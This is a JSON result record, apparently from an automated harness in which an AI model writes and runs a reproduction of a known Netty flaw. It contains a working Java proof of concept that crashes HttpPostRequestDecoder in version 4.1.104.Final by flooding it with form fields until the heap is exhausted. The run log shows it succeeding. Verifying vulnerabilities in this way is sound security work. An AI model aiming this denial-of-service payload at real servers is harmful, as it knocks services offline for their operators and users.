@@ -1,0 +1,57 @@
+{
+ "eid": "sentinel-netty-4.1.31",
+ "component": "io.netty:netty-codec-http",
+ "version": "4.1.104.Final",
+ "fixed": "4.1.108.Final",
+ "verdict": "triggered",
+ "attempts": [
+  {
+   "eid": "sentinel-netty-4.1.31",
+   "attempt": 1,
+   "usage": {
+    "completion_tokens": 34346,
+    "completion_tokens_details": {
+     "reasoning_tokens": 32561,
+     "text_tokens": 1784
+    },
+    "prompt_tokens": 2274,
+    "prompt_tokens_details": {
+     "cached_tokens": 512,
+     "image_tokens": 0,
+     "text_tokens": 2274
+    },
+    "total_tokens": 36620
+   },
+   "finish_reason": "stop",
+   "elapsed": 208.4,
+   "plan": {
+    "surface": "io.netty.handler.codec.http.multipart.HttpPostRequestDecoder via new HttpPostRequestDecoder(HttpRequest) and offer(HttpContent) on a chunked application/x-www-form-urlencoded request body",
+    "files": [
+     {
+      "path": "Repro.java",
+      "content": "import io.netty.buffer.Unpooled;\nimport io.netty.handler.codec.http.DefaultHttpContent;\nimport io.netty.handler.codec.http.DefaultHttpRequest;\nimport io.netty.handler.codec.http.HttpHeaderNames;\nimport io.netty.handler.codec.http.HttpHeaderValues;\nimport io.netty.handler.codec.http.HttpMethod;\nimport io.netty.handler.codec.http.HttpRequest;\nimport io.netty.handler.codec.http.HttpVersion;\nimport io.netty.handler.codec.http.multipart.HttpPostRequestDecoder;\nimport io.netty.util.ReferenceCountUtil;\nimport io.netty.util.ResourceLeakDetector;\nimport io.netty.util.Version;\n\nimport java.nio.charset.StandardCharsets;\nimport java.util.Map;\n\npublic final class Repro {\n    private static final int CHUNK_BYTES = 512;\n\n    public static void main(String[] args) {\n        System.out.println(\"LIBVERSION=\" + version());\n        System.out.println(\"SURFACE=HttpPostRequestDecoder.offer(HttpContent) with chunked application/x-www-form-urlencoded body\");\n        try {\n            ResourceLeakDetector.setLevel(ResourceLeakDetector.Level.DISABLED);\n        } catch (Throwable ignored) {\n        }\n\n        long offeredBytes = 0L;\n        long offeredFields = 0L;\n        boolean oom = false;\n        String observed = \"none\";\n        HttpPostRequestDecoder decoder = null;\n        HttpRequest request = null;\n\n        long deadline = System.currentTimeMillis() + 100000L;\n        try {\n            request = new DefaultHttpRequest(HttpVersion.HTTP_1_1, HttpMethod.POST, \"/\");\n            request.headers().set(HttpHeaderNames.CONTENT_TYPE, \"application/x-www-form-urlencoded\");\n            request.headers().set(HttpHeaderNames.TRANSFER_ENCODING, HttpHeaderValues.CHUNKED);\n            decoder = new HttpPostRequestDecoder(request);\n\n            while (System.currentTimeMillis() < deadline) {\n                long inChunk = 0L;\n                StringBuilder sb = new StringBuilder(CHUNK_BYTES + 32);\n                while (sb.length() < CHUNK_BYTES) {\n                    sb.append('f').append(offeredFields + inChunk).append(\"=v&\");\n                    inChunk++;\n                }\n                byte[] body = sb.toString().getBytes(StandardCharsets.US_ASCII);\n                DefaultHttpContent content = new DefaultHttpContent(Unpooled.wrappedBuffer(body));\n                try {\n                    decoder.offer(content);\n                    offeredBytes += body.length;\n                    offeredFields += inChunk;\n                } finally {\n                    if (content.refCnt() > 0) {\n                        ReferenceCountUtil.release(content);\n                    }\n                }\n            }\n        } catch (OutOfMemoryError e) {\n            oom = true;\n            observed = \"OutOfMemoryError\";\n        } catch (Throwable t) {\n            observed = t.getClass().getName();\n        }\n\n        if (oom) {\n            decoder = null;\n            request = null;\n            for (int i = 0; i < 3; i++) {\n                try {\n                    System.gc();\n                } catch (Throwable ignored) {\n                }\n            }\n        }\n\n        System.out.println(\"FIELDS_OFFERED_AT_LEAST=\" + offeredFields);\n        System.out.println(\"BYTES_OFFERED_AT_LEAST=\" + offeredBytes);\n        System.out.println(\"OBSERVED=\" + observed);\n\n        String token;\n        if (oom) {\n            token = \"HEAP_EXHAUSTED\";\n        } else if (!\"none\".equals(observed)) {\n            String o = observed.toLowerCase();\n            if (o.contains(\"toolong\") || o.contains(\"toomany\") || o.contains(\"maxfield\")\n                    || o.contains(\"maxbuffer\") || o.contains(\"limit\")) {\n                token = \"LIMIT_ENFORCED\";\n            } else {\n                token = \"PARSER_REJECTED\";\n            }\n        } else {\n            long retained = -1L;\n            long bodyCount = -1L;\n            try {\n                System.gc();\n                Thread.sleep(250L);\n                System.gc();\n                Runtime rt = Runtime.getRuntime();\n                retained = rt.totalMemory() - rt.freeMemory();\n            } catch (Throwable ignored) {\n                retained = -2L;\n            }\n            try {\n                bodyCount = decoder.getBodyHttpDatas().size();\n            } catch (Throwable ignored) {\n                bodyCount = -1L;\n            }\n            System.out.println(\"RETAINED_BYTES=\" + retained);\n            System.out.println(\"BODYLIST_SIZE=\" + bodyCount);\n            if (retained > 64L * 1024L * 1024L && offeredBytes > 0L && retained > offeredBytes * 8L) {\n                token = \"MEMORY_AMPLIFIED\";\n            } else if (bodyCount > 100000L) {\n                token = \"RESOURCE_EXHAUSTED\";\n            } else {\n                token = \"NO_FAULT\";\n            }\n        }\n        System.out.println(\"RESULT=\" + token);\n    }\n\n    private static String version() {\n        try {\n            Map<String, Version> versions = Version.identify();\n            Version v = versions.get(\"netty-codec-http\");\n            if (v != null) {\n                String s = v.artifactVersion();\n                if (s != null && !s.isEmpty()) {\n                    return s;\n                }\n            }\n        } catch (Throwable ignored) {\n        }\n        try {\n            String s = HttpPostRequestDecoder.class.getPackage().getImplementationVersion();\n            if (s != null && !s.isEmpty()) {\n                return s;\n            }\n        } catch (Throwable ignored) {\n        }\n        return \"unknown\";\n    }\n}\n"
+     }
+    ],
+    "run": {
+     "kind": "java",
+     "main_class": "Repro"
+    },
+    "expect": {
+     "fault_token": "HEAP_EXHAUSTED",
+     "why": "HttpPostRequestDecoder in 4.1.104.Final has no limit on the number of form fields or buffered form bytes. Feeding a chunked application/x-www-form-urlencoded body made of many small uniquely named fields makes the decoder accumulate every parsed MemoryAttribute in bodyListHttpData/bodyMapHttpData; with enough fields the 256 MB heap is exhausted, which the program observes as OutOfMemoryError."
+    },
+    "rationale": "The downstream project constructs HttpPostRequestDecoder from the incoming HTTP request and feeds body chunks to it. The reproduction replays exactly that entry point: new HttpPostRequestDecoder(request) on a POST with Transfer-Encoding: chunked and Content-Type: application/x-www-form-urlencoded, followed by repeated offer(DefaultHttpContent) calls. The attacker-controlled body contains many tiny urlencoded fields. Since 4.1.104.Final predates the maxFields/maxBufferedBytes fix, the decoder retains every field and the program reports the real runtime effect (heap exhaustion) rather than a synthetic delay or allocation. LIBVERSION is obtained at runtime from Netty's Version.identify()."
+   },
+   "rc": 0,
+   "elapsed_run": 3.16,
+   "stdout": "LIBVERSION=4.1.104.Final\r\nSURFACE=HttpPostRequestDecoder.offer(HttpContent) with chunked application/x-www-form-urlencoded body\r\nFIELDS_OFFERED_AT_LEAST=908762\r\nBYTES_OFFERED_AT_LEAST=8976510\r\nOBSERVED=OutOfMemoryError\r\nRESULT=HEAP_EXHAUSTED\r\n",
+   "stderr": "",
+   "grade": "fault",
+   "token": "HEAP_EXHAUSTED",
+   "why": "the program reported an adverse effect"
+  }
+ ],
+ "token": "HEAP_EXHAUSTED",
+ "attempt_used": 1,
+ "wall_s": 211.5
+}
